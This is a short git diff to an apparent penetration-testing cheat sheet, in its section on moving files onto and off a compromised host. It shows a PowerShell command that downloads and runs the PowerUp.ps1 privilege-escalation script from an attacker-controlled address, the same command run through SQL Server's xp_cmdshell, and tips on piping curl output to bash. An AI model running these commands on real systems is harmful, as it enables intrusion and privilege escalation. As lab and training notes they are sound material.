@@ -226,7 +226,7 @@ to verify it is behaving like an smtp server
 ## Infiltration/Exfiltration
 * wget
 * Windows powershell version of wget ex:
-IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')
+IEX(New-Object Net.WebClient).downloadString('http://10.10.14.15:8000/PowerUp.ps1')
    * If you are in cmd.exe, or using xp_cmdshell, you need to type "powershell" first and put the whole command in quotes( SQL> xp_cmdshell "powershell IEX(New-Object Net.WebClient).DownloadString('http://10.10.14.15:8000/PowerUp.ps1')"
 * curl - piping curl output to bash will allow you to execute file without downloading. Can also upload files to webserver
 * base64 encode file, copy contents, then paste where needed
